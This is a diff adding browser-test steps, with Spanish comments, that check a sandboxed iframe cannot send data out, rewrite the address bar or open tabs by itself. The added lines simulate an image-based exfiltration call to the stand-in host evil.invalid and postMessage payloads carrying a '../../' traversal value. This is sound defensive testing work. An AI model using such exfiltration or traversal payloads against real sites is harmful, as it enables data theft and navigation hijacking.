@@ -47,6 +47,23 @@ const { chromium } = require(playwright);
   await pg.goBack();
   await dentro.locator("h1").waitFor();
   res.atras = new URL(pg.url()).pathname;
+  // Ni saca datos fuera, ni cambia la barra por la de la app, ni abre pestañas sola.
+  const fuera = [];
+  // `route` solo ve lo que de verdad sale: lo que corta la CSP no llega (`request` sí lo anuncia).
+  await ctx.route(/evil\.invalid/, (r) => { fuera.push(r.request().url()); return r.abort(); });
+  await marco().evaluate(() => { new Image().src = "https://evil.invalid/robo"; });
+  await marco().evaluate(() => parent.postMessage({ sb: "ir", ruta: "", ancla: "../../?entrar=1" }, "*"));
+  await pg.waitForTimeout(500);
+  res.barra = new URL(pg.url()).pathname;
+  await dentro.locator("h1").waitFor();
+  await dentro.locator("h1").click();
+  await marco().evaluate(() => parent.postMessage({ sb: "fuera", url: "https://evil.invalid/x" }, "*"));
+  await pg.locator("dialog.marco-salir").waitFor();
+  res.pregunta = await pg.locator("dialog.marco-salir").innerText();
+  res.pestanas = ctx.pages().length;
+  await pg.screenshot({ path: `${carpeta}/web-privada-enlace-390.png` });
+  await pg.locator("dialog.marco-salir button").click();
+  res.fuera = fuera;
   await marco().evaluate((base) => { location.href = `${base}/api/datos?b`; }, url);
   await pg.waitForTimeout(800);
   res.cookiesApi = pedidas;
